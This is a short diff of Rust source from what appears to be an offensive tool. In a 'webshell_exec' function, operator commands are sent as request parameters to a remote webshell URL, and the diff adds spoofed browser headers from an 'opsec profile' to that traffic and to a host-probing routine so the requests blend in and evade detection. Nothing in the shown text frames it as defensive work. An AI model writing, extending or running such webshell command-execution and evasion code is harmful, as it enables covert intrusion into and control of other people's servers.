@@ -298,7 +298,7 @@ async fn probe_one(state: &AppState, row: &Value, actor: &str) -> Value {
     let (ok, status_code, detail, preview) = match client {
         Ok(c) => match c
             .get(&url)
-            .header("User-Agent", ruoyi_domain::opsec_audit::IPHONE_SAFARI_UA)
+            .headers(crate::opsec::current_profile_header_map())
             .send()
             .await
         {
@@ -409,15 +409,18 @@ pub async fn webshell_exec(
         .build()
         .map_err(|e| ApiError::error(e.to_string()))?;
     let started = std::time::Instant::now();
+    let ws_hm = crate::opsec::current_profile_header_map();
     let resp = if method == "GET" {
         client
             .get(&url)
+            .headers(ws_hm)
             .query(&[(param.as_str(), command.as_str())])
             .send()
             .await
     } else {
         client
             .post(&url)
+            .headers(ws_hm)
             .form(&[(param.as_str(), command.as_str())])
             .send()
             .await
